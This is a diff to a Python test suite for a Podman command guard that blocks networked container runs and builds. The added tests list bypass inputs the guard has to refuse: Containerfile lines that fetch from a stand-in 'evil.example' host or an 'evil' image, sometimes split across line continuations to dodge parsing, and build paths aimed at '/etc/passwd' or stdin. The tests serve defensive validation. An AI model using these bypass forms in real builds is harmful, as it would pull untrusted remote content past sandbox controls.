@@ -16,6 +16,7 @@ import hashlib
 import io
 import os
 import pathlib
+import pwd
 import re
 import sys
 import time
@@ -30,6 +31,7 @@ from tools.dashboard.tests.test_box import refused
 from tools.dashboard.tests.test_box_steps import NPM_INSTALL, PNPM_INSTALL, StepCase
 
 DASHBOARD = pathlib.Path(__file__).resolve().parents[1]
+HOME = pwd.getpwuid(os.getuid()).pw_dir
 SID = '1' * 32
 RELAY = 'egress relay'
 PLAN = 'docs/prds/prd_l1.md'
@@ -219,17 +221,22 @@ class TheGuardAdmitsNoNetworkButNone(guard_tests.Base):
                     guard_shape = ['build', '--pull=never', word, '--tag', BUILD_TAG, '--file', self.cf, self.top]
                     self.assertCommandRefused(self.hand(guard_shape), RELAY)                              # the guard alone, a command that host_command never saw
 
-    def test_the_build_argv_images_py_writes_is_refused_by_the_one_builder_and_by_the_host_runner(self):
-        build = images.build_argv('userspace', containerfile=self.top + '/Containerfile', context=self.top + '/context', tag=BUILD_TAG, canary=None, iidfile=self.top + '/iid')
-        self.assertIn('--network=' + images.BUILD_NETWORK, build)                    # images.py (S1) still names the pasta build network: it is the guard that refuses it
+    def test_the_build_argv_images_py_writes_is_accepted_and_the_old_pasta_form_is_refused_by_the_one_builder_and_by_the_host_runner(self):
+        """images.py (S1) now writes `--network=none` itself; the guard still refuses the word it used to write, in every place that judges a build."""
+        build = images.build_argv('userspace', containerfile=self.cf, context=self.top, tag=BUILD_TAG, iidfile=self.top + '/iid')
+        self.assertEqual([w for w in build if w.startswith('--net')], ['--network=none'])
+        box.check_build_args(build)
+        box.host_command([box.PODMAN, *build], wrapper=True)
+        old = [box.IMAGE_BUILD_NETWORK if w == '--network=none' else w for w in build]
         before = self.calls()
         with self.assertRaisesRegex(box.PodmanRefused, 'egress relay'):
-            box.host_command([box.PODMAN, *build], wrapper=True)
+            box.host_command([box.PODMAN, *old], wrapper=True)
         with self.assertRaisesRegex(box.PodmanRefused, 'egress relay'):
-            self.go(build)
+            self.go(old)
         with self.assertRaisesRegex(box.PodmanRefused, 'egress relay'):
-            box.HostRunner().podman(build, timeout=10)
+            box.HostRunner().podman(old, timeout=10)
         self.assertEqual(self.calls(), before, 'no process was started')
+
 
     # ---- no-network round 2 (R-NONET-P2-1) -------------------------------------------------------------------------------------------------------------------------
 
@@ -240,20 +247,128 @@ class TheGuardAdmitsNoNetworkButNone(guard_tests.Base):
             self.assertRefused(['run', '--rm', '--pull=never', '--cap-drop=all', f'--network={network}', IMAGE, 'x'], 'egress relay')
             self.assertRefused(['build', '--pull=never', f'--network={network}', '--tag', BUILD_TAG, '--file', self.cf, self.top], 'egress relay')
 
+    # ---- post-review round (c4fd535), S-P3-1 ---------------------------------------------------------------------------------------------------------------------
+
+    RUN_BASE = ['--rm', '--pull=never', '--cap-drop=all', '--network=none']
+
+    def test_a_single_value_option_given_twice_is_refused_for_run_create_and_build(self):
+        """(a) Podman lets the LAST `--pull` win: `--pull=never --pull=always` passed a check that only looked for the first. Every option that is not a list is refused when repeated."""
+        for verb in ('run', 'create'):
+            extra = ['--name', box.probe_name('rep')] if verb == 'create' else []
+            for label, words in {'pull always after': ['--pull=always'], 'pull newer': ['--pull=newer'], 'pull never twice': ['--pull=never'], 'pull spaced': ['--pull', 'always'],
+                                 'memory by both names': ['-m', '1g', '--memory', '2g'], 'rm twice': ['--rm'], 'read-only twice': ['--read-only', '--read-only=false'],
+                                 'timeout twice': ['--timeout', '1', '--timeout', '2'], 'workdir by both names': ['-w', '/a', '--workdir', '/b'], 'shm twice': ['--shm-size=1g', '--shm-size=2g'],
+                                 'stop signal twice': ['--stop-signal=SIGTERM', '--stop-signal=SIGKILL'], 'network twice': ['--network=none'], 'interactive by both names': ['-i', '--interactive'],
+                                 'no-hosts twice': ['--no-hosts', '--no-hosts=false'], 'http-proxy twice': ['--http-proxy=false', '--http-proxy=false'],
+                                 'entrypoint twice': ['--entrypoint', '/a', '--entrypoint', '/b'], 'pids twice': ['--pids-limit', '1', '--pids-limit', '2']}.items():
+                with self.subTest(verb=verb, label=label):
+                    self.assertRefused([verb, *self.RUN_BASE, *extra, *words, IMAGE, 'x'], 'twice')
+            self.assertRefused([verb, '--rm', '--pull=never', '--pull=always', '--cap-drop=all', '--network=none', *extra, IMAGE, 'x'], 'twice')
+            self.assertRefused([verb, '--rm', '--pull=always', '--pull=never', '--cap-drop=all', '--network=none', *extra, IMAGE, 'x'], 'twice')
+        build = ['build', '--pull=never', '--network=none', '--tag', BUILD_TAG, '--file', self.cf, self.top]
+        for label, words in {'pull always': ['--pull=always'], 'pull newer spaced': ['--pull', 'newer'], 'pull never twice': ['--pull=never'], 'file by both names': ['-f', self.cf],
+                             'no-cache twice': ['--no-cache', '--no-cache'], 'layers twice': ['--layers=false', '--layers=true'], 'http-proxy twice': ['--http-proxy=false', '--http-proxy=false'],
+                             'iidfile twice': ['--iidfile', self.top + '/a', '--iidfile', self.top + '/b']}.items():
+            with self.subTest(build=label):
+                self.assertRefused([*build[:1], *words, *build[1:]], 'twice|only one --iidfile|writes one')
+        self.assertRefused(['build', '--pull=always', *build[1:2], '--pull=never', *build[2:]], 'twice')
+
+    def test_a_list_option_may_still_repeat_and_the_options_of_the_other_calls_are_judged_the_same(self):
+        self.assertAllowed(['run', *self.RUN_BASE, '--label', 'a=b', '--label', 'c=d', '--env', 'A=1', '-e', 'B=2', '--security-opt', 'no-new-privileges', '--security-opt=no-new-privileges',
+                            '--tmpfs', '/t:rw', '--tmpfs', '/u:rw', IMAGE, 'x'])
+        self.assertAllowed(['build', '--pull=never', '--network=none', '--tag', BUILD_TAG, '-t', BUILD_TAG.replace('aaaaaaaaaaaa', 'bbbbbbbbbbbb'), '--label', 'a=b', '--label', 'c=d',
+                            '--file', self.cf, self.top])
+        self.assertAllowed(['ps', '--filter', 'label=a=b', '-f', 'label=c=d'])
+        self.assertRefused(['ps', '--format', '{{.ID}}', '--format', '{{.Names}}'], 'twice')
+        self.assertRefused(['ps', '-q', '--quiet'], 'twice')
+        self.assertRefused(['inspect', '--format', 'a', '-f', 'b', IMAGE], 'twice')
+        self.assertRefused(['images', '--format', 'a', '--format', 'b'], 'twice')
+        self.assertRefused(['rm', '-f', '--force', 'x'], 'twice')
+        self.assertRefused(['rm', '--force', '--force', 'x'], 'twice')
+
+    def test_a_proxy_for_a_box_or_a_build_and_a_writable_root_are_refused(self):
+        for words in (['--http-proxy'], ['--http-proxy=true'], ['--http-proxy=1']):
+            self.assertRefused(['run', *[w for w in self.RUN_BASE], *words, IMAGE, 'x'])
+        for words in (['--read-only=false'], ['--read-only=0']):
+            self.assertRefused(['run', *self.RUN_BASE, *words, IMAGE, 'x'])
+        self.assertAllowed(['run', *self.RUN_BASE, '--http-proxy=false', '--read-only', IMAGE, 'x'])
+        self.assertAllowed(['run', *self.RUN_BASE, '--read-only=true', IMAGE, 'x'])
+        for words in (['--http-proxy'], ['--http-proxy=true']):
+            self.assertRefused(['build', '--pull=never', '--network=none', *words, '--tag', BUILD_TAG, '--file', self.cf, self.top])
+
+    def test_a_containerfile_named_dot_in_is_refused_in_any_case_and_no_other_name_runs_the_preprocessor(self):
+        """(b) Podman runs a Containerfile whose name ends in `.in` through `cpp`: `#include` and `#define` add text the guard never read."""
+        for name in ('Containerfile.in', 'Containerfile.IN', 'Containerfile.In', 'Containerfile.iN', 'x.in', '.in', 'a.b.in'):
+            path = self.top + '/' + name
+            pathlib.Path(path).write_text('FROM scratch\n#include "other"\n')
+            argv = ['build', '--pull=never', '--network=none', '--tag', BUILD_TAG, '--file', path, self.top]
+            with self.subTest(name):
+                self.assertRefused(argv, r'\*\.in')
+                self.assertRefused(['build', '--pull=never', '--network=none', '--tag', BUILD_TAG, '-f', path, self.top], r'\*\.in')
+        for name in ('Containerfile.input', 'Containerfile.in.txt', 'Containerfile.inx', 'in', 'Containerfile.i'):
+            path = self.top + '/' + name
+            pathlib.Path(path).write_text('FROM scratch\n')
+            self.assertAllowed(['build', '--pull=never', '--network=none', '--tag', BUILD_TAG, '--file', path, self.top])
+        # the production allowlist (images.py's argv) refuses the name too
+        template = ['build', '--pull=never', '--no-cache', '--layers=false', '--network=none', '--no-hosts', '--http-proxy=false', '--tag', BUILD_TAG, '--file', self.top + '/Containerfile', self.top]
+        box.check_build_args(template)
+        for name in ('Containerfile.in', 'Containerfile.IN'):
+            argv = [w if w != self.top + '/Containerfile' else self.top + '/' + name for w in template]
+            self.assertIn('cpp', refused(self, box.check_build_args, argv))
+
+    def test_no_other_way_to_name_a_containerfile_or_a_context_reaches_a_url_or_a_stream(self):
+        context = self.top
+        build = lambda *words: ['build', '--pull=never', '--network=none', '--tag', BUILD_TAG, *words]
+        for file in ('-', '', 'https://example.com/Containerfile', 'HTTP://example.com/c', 'ftp://example.com/c', 'git@github.com:org/repo.git', 'git://example.com/r.git', 'Containerfile',
+                     './Containerfile', '../Containerfile', 'file:///etc/passwd', '/dev/stdin', '/proc/self/fd/0', '/dev/fd/0', self.top + '/../Containerfile', '/etc/passwd', '/tmp/oc-box-scratch-nope/x'):
+            with self.subTest(file=file):
+                self.assertRefused(build('--file', file, context))
+        for target in ('https://example.com/ctx.tar', 'http://169.254.1.2/', 'git://example.com/r.git', 'git@github.com:org/repo.git', 'github.com/org/repo', 'ctx', '-', '.', '/', HOME, '/etc'):
+            with self.subTest(context=target):
+                self.assertRefused(build('--file', self.cf, target))
+        self.assertRefused(build('--file', self.cf), 'argument|needs|takes')                 # no context at all
+        self.assertRefused(build('--file', self.cf, context, 'https://example.com/ctx.tar'))       # a second positional
+
+    def test_pull_is_refused_with_the_networked_refusal_whatever_it_names_and_whatever_proxy_it_has(self):
+        """(c) `pull NAME@sha256:<64 hex>` with a caller-chosen `http_proxy` let the host fetch from any registry."""
+        digest = '@sha256:' + 'a' * 64
+        for reference in ('docker.io/library/ubuntu' + digest, 'quay.io/x/y' + digest, '127.0.0.1:9/x' + digest, 'localhost/oc-dashboard-userspace' + digest, 'ubuntu' + digest):
+            for words in ([reference], ['-q', reference], ['--quiet', reference]):
+                with self.subTest(words):
+                    self.assertRefused(['pull', *words], RELAY)
+                    with self.assertRaisesRegex(box.PodmanRefused, RELAY):
+                        box.host_command([box.PODMAN, 'pull', *words], wrapper=True, extra_env=(('http_proxy', 'http://169.254.1.2:3128'),))
+            self.assertIn(RELAY, refused(self, box.check_host_podman, ['pull', reference]))
+        self.assertRefused(['pull', 'ubuntu:latest'], RELAY)
+        self.assertRefused(['pull'], RELAY)
+
+    def test_nothing_else_of_the_guard_can_make_the_host_fetch(self):
+        """The subcommands that fetch or bring an image in from outside (`load`, `import`, `search`, `manifest`, `image pull`, `artifact`, `farm`, `login`, `kube play`, `pod`, `machine`, `system`, `save`) are not commands this lane runs."""
+        digest = '@sha256:' + 'a' * 64
+        for words in (['load', '-i', self.top + '/x.tar'], ['load', '--input=https://example.com/x.tar'], ['image', 'load', '-i', self.top + '/x.tar'], ['import', 'https://example.com/x.tar'],
+                      ['image', 'import', 'https://example.com/x.tar'], ['container', 'import', '-'], ['search', 'ubuntu'], ['image', 'search', 'ubuntu'], ['image', 'pull', 'ubuntu' + digest],
+                      ['manifest', 'add', 'x', 'docker://x'], ['manifest', 'push', 'x'], ['push', 'x', 'docker://x'], ['image', 'push', 'x'], ['artifact', 'pull', 'x'], ['farm', 'build', 'x'],
+                      ['login', 'docker.io'], ['kube', 'play', 'https://example.com/x.yaml'], ['pod', 'create'], ['machine', 'init'], ['system', 'service'], ['save', 'x'], ['image', 'save', 'x'],
+                      ['auto-update'], ['create', '--pull=always', IMAGE], ['volume', 'create'], ['network', 'create', 'x'], ['secret', 'create', 'x', 'y'], ['exec', 'x', 'true']):
+            with self.subTest(words):
+                self.assertRefused(words)
+        for words in (['load'], ['import', 'https://example.com/x'], ['search', 'x'], ['image', 'load'], ['manifest'], ['push', 'x']):
+            refused(self, box.check_host_podman, words)
+
     def test_a_run_a_create_or_a_build_that_names_no_network_is_refused_and_so_is_one_that_names_two(self):
         """The engine's default is what a call that names no network gets (pasta, before containers.conf pinned `netns = "none"`): the guard requires exactly one `--network=none`."""
         run = ['run', '--rm', '--pull=never', '--cap-drop=all']
         create = ['create', '--rm', '--pull=never', '--cap-drop=all', '--name', box.probe_name('nonet')]
         for head in (run, create):
             self.assertRefused([*head, IMAGE, '/bin/true'], 'egress relay')
-            self.assertRefused([*head, '--network=none', '--network=none', IMAGE, '/bin/true'], 'egress relay')
-            self.assertRefused([*head, '--network=none', '--network', 'none', IMAGE, '/bin/true'], 'egress relay')
+            self.assertRefused([*head, '--network=none', '--network=none', IMAGE, '/bin/true'], 'twice|egress relay')
+            self.assertRefused([*head, '--network=none', '--network', 'none', IMAGE, '/bin/true'], 'twice|egress relay')
             self.assertRefused([*head, '--network', 'pasta', IMAGE, '/bin/true'], 'egress relay')
             self.assertAllowed([*head, '--network=none', IMAGE, '/bin/true'])
             self.assertAllowed([*head, '--network', 'none', IMAGE, '/bin/true'])
         build = ['build', '--pull=never', '--tag', BUILD_TAG, '--file', self.cf, self.top]
         self.assertRefused(build, 'egress relay')
-        self.assertRefused(['build', '--pull=never', '--network=none', '--network=none', '--tag', BUILD_TAG, '--file', self.cf, self.top], 'egress relay')
+        self.assertRefused(['build', '--pull=never', '--network=none', '--network=none', '--tag', BUILD_TAG, '--file', self.cf, self.top], 'twice|egress relay')
         self.assertAllowed(['build', '--pull=never', '--network=none', '--tag', BUILD_TAG, '--file', self.cf, self.top])
 
     def test_the_committed_configurations_default_to_no_network_and_their_pins_follow_the_files(self):
@@ -265,7 +380,7 @@ class TheGuardAdmitsNoNetworkButNone(guard_tests.Base):
     def test_a_build_reads_its_containerfile_from_a_file_never_from_stdin(self):
         base = ['build', '--pull=never', '--network=none', '--tag', BUILD_TAG]
         for words in (['--file', '-'], ['-f', '-'], [], ['--file', self.cf, '--file', self.cf], ['--file', self.cf, '-f', self.cf]):
-            self.assertRefused([*base, *words, self.top], 'Containerfile')
+            self.assertRefused([*base, *words, self.top], 'Containerfile|twice')
         self.assertAllowed([*base, '-f', self.cf, self.top])
         self.assertAllowed([*base, '--file', self.cf, self.top])
         for path in (self.top + '/missing', '/etc/passwd', self.top):
@@ -367,6 +482,70 @@ class TheGuardAdmitsNoNetworkButNone(guard_tests.Base):
                 self.assertIsNone(box.containerfile_problem(text.encode()), text)
         self.assertTrue(box.containerfile_problem(b'FROM later\nFROM scratch AS later\n'), 'a stage named only after its use is not an earlier stage')
 
+    def test_the_external_reviews_bypass_inputs_are_refused(self):
+        """External review S-P2-1: every one of these returned None before (line continuations joined with a space, upper-case --mount keys, COPY not judged like ADD, a numeric --from out of range)."""
+        probes = {
+            'AD + D': 'FROM scratch\nAD\\\nD https://evil.example/a /a\n',
+            'URL split after the scheme': 'FROM scratch\nADD https:/\\\n/evil.example/a /a\n',
+            'URL split at the colon': 'FROM scratch\nADD http:\\\n//evil.example/a /a\n',
+            'JSON URL split': 'FROM scratch\nADD ["https:/\\\n/evil.example/a", "/a"]\n',
+            'RU + N ssh': 'FROM scratch\nRU\\\nN --mount=type=ssh id\n',
+            'mount key split': 'FROM scratch\nRUN --mount=type=bind,fr\\\nom=docker.io/evil/img:latest,target=/x id\n',
+            'CO + PY': 'FROM scratch\nCO\\\nPY --from=docker.io/evil/img:latest /a /b\n',
+            'FR + OM': 'FR\\\nOM docker.io/evil/img:latest\n',
+            'TYPE=ssh': 'FROM scratch\nRUN --mount=TYPE=ssh id\n',
+            'TYPE=secret': 'FROM scratch\nRUN --mount=TYPE=secret,id=mysec id\n',
+            'FROM= an image': 'FROM scratch\nRUN --mount=type=bind,FROM=docker.io/evil/img:latest,target=/x id\n',
+            'Type= and From=': 'FROM scratch\nRUN --mount=Type=bind,From=docker.io/evil/img:latest,target=/x id\n',
+            'COPY a URL': 'FROM scratch\nCOPY https://evil.example/payload /a\n',
+            'COPY git@': 'FROM scratch\nCOPY git@github.com:evil/repo.git /a\n',
+            'COPY --checksum': 'FROM scratch\nCOPY --checksum=sha256:0000 https://evil.example/a /a\n',
+            'COPY --checksum alone': 'FROM scratch\nCOPY --checksum=sha256:0000 a /a\n',
+            'COPY a .git source': 'FROM scratch\nCOPY some/repo.git /a\n',
+            'COPY a variable': 'FROM scratch\nCOPY $SOURCE /a\n',
+            'COPY --from= a variable': 'FROM scratch\nCOPY --from=$STAGE /a /b\n',
+            'COPY --from a number out of range': 'FROM scratch\nCOPY --from=5 /a /b\n',
+            'COPY --from itself': 'FROM scratch\nCOPY --from=0 /a /b\n',
+            'COPY --from the current alias': 'FROM scratch AS here\nCOPY --from=here /a /b\n',
+            'RUN --mount from a number out of range': 'FROM scratch\nRUN --mount=type=bind,from=7,target=/x id\n',
+            'RUN --mount from itself': 'FROM scratch AS here\nRUN --mount=type=bind,from=here,target=/x id\n',
+            'RUN --mount from the current number': 'FROM scratch\nFROM scratch\nRUN --mount=type=bind,from=1,target=/x id\n',
+            'ONBUILD COPY a URL': 'FROM scratch\nONBUILD COPY https://evil.example/a /a\n',
+            'a continuation in an ordinary instruction': 'FROM scratch\nLABEL a=b \\\n  c=d\n',
+            'a continuation in a RUN': 'FROM scratch\nRUN true \\\n  && true\n',
+            'a continuation after an unquoted heredoc': 'FROM scratch\nRUN <<EOF\ntrue \\\n  && true\nEOF\n',
+            'a continuation after a dash heredoc': 'FROM scratch\nRUN <<-EOF\ntrue \\\n  && true\nEOF\n',
+            'a continuation in a heredoc of another instruction': 'FROM scratch\nCOPY <<EOF /x\na \\\n b\nEOF\n',
+            'a continuation after trailing blanks': 'FROM scratch\nRUN true \\ \t\n',
+        }
+        for label, text in probes.items():
+            with self.subTest(label):
+                self.assertTrue(box.containerfile_problem(text.encode()), label)
+                self.assertRefused(self.containerfile_build(text), 'Containerfile')
+
+    def test_a_line_continuation_is_allowed_only_in_the_body_of_the_heredoc_the_committed_files_use(self):
+        body = "FROM scratch\nRUN <<'SCRIPT'\nset -eu\nprintf '%s\\n' \\\n    'a' \\\n    'b'\nSCRIPT\nLABEL a=b\n"
+        self.assertIsNone(box.containerfile_problem(body.encode()))
+        self.assertIsNone(box.containerfile_problem(body.replace('RUN <<', 'RUN --mount=type=bind,target=/x <<').encode()))
+        # the terminator ends the body at the first line that is the tag once stripped; what follows is judged as instructions again
+        self.assertTrue(box.containerfile_problem(body.replace("SCRIPT\nLABEL", "SCRIPT \nADD https://evil.example/a /a\nLABEL").encode()), 'an instruction after a lenient terminator')
+        self.assertTrue(box.containerfile_problem(body.replace("SCRIPT\nLABEL", "SCRIPT\nADD https://evil.example/a /a\nLABEL").encode()))
+        self.assertTrue(box.containerfile_problem(body.replace("'SCRIPT'", '"SCRIPT"').encode()), 'only the single-quoted form is a heredoc here')
+        self.assertTrue(box.containerfile_problem(("FROM scratch\nRUN <<'SCRIPT'\nset -eu\nprintf a \\\n b\n").encode()) is None, 'an unterminated body is the builder\'s error, not a hole')
+        # the same text is judged line by line when it is not a RUN heredoc
+        self.assertTrue(box.containerfile_problem(body.replace('RUN <<', 'COPY <<').encode()))
+
+    def test_a_numeric_from_is_bounded_by_the_stages_before_it_and_mount_keys_are_read_in_any_case(self):
+        two = 'FROM scratch AS a\nFROM scratch AS b\n'
+        for text in (f'{two}COPY --from=0 /x /y\n', f'{two}COPY --from=a /x /y\n', f'{two}COPY --from=A /x /y\n', f'{two}RUN --mount=type=bind,from=0,target=/x true\n',
+                     f'{two}RUN --mount=TYPE=bind,FROM=a,TARGET=/x true\n', f'{two}RUN --mount=Type=cache,Target=/c true\n', f'{two}RUN --mount=type=bind,From=a,target=/x true\n'):
+            with self.subTest(text):
+                self.assertIsNone(box.containerfile_problem(text.encode()), text)
+        for text in (f'{two}COPY --from=1 /x /y\n', f'{two}COPY --from=b /x /y\n', f'{two}COPY --from=2 /x /y\n', f'{two}COPY --from=00001 /x /y\n', f'{two}RUN --mount=type=bind,from=1,target=/x true\n',
+                     f'{two}RUN --mount=TYPE=SSH true\n', f'{two}RUN --mount=Type=Secret,id=x true\n', f'{two}RUN --mount=type=bind,FROM=b,target=/x true\n'):
+            with self.subTest(text):
+                self.assertTrue(box.containerfile_problem(text.encode()), text)
+
     def test_a_copy_from_must_name_an_earlier_stage_and_a_run_mount_must_not_fetch(self):
         base = 'FROM scratch AS src\nCOPY a /a\nFROM scratch\n'
         for line in ('COPY --from=docker.io/library/ubuntu /etc /x', 'COPY --from=ubuntu:latest /a /a', 'COPY --from=$STAGE /a /a', 'COPY --from=later /a /a', 'COPY --from /a /a',
@@ -447,7 +626,7 @@ class TheCommandsThatRefuse(BoundedTestCase):
         self.assertEqual(self.s.calls(), [])
 
     def test_run_canary_starts_no_listener_and_no_host_process_besides_its_one_box(self):
-        """Codex's finding on the canary listener (stopped before the cleanup it was meant to cover): no listener path survives in `run_canary`. It asks Podman for one `canary-none` box and its removal, and
+        """The external review's finding on the canary listener (stopped before the cleanup it was meant to cover): no listener path survives in `run_canary`. It asks Podman for one `canary-none` box and its removal, and
         starts no `podman unshare` program (the only way the pinned listener runs)."""
         self.s.ready(repo=False)
         self.s.set_conf({'stdout': 'env_canary=1\nproxy=0\n'})
@@ -532,7 +711,7 @@ class NoProductFileWritesANetworkWordButTheOnesListed(BoundedTestCase):
             '--network=none', 'canary-pasta', '--network=pasta:--map-guest-addr,none', '--network', '--net',
             r'--net(work)?(=|\Z)', ' --network=', ' build --network=', '--pull=never', '--tag', '--file',
         },
-        'images.py': {'pasta:--map-guest-addr,none', '--network='},
+        'images.py': {'--network=none'},
         'gate.py': {'--network'},
     }
     PIECES = (re.compile(r'^no networked step runs until the egress relay lands \(docs/prds/prd_l1\.md\)'), re.compile(r'every box runs with --network=none for now$'),
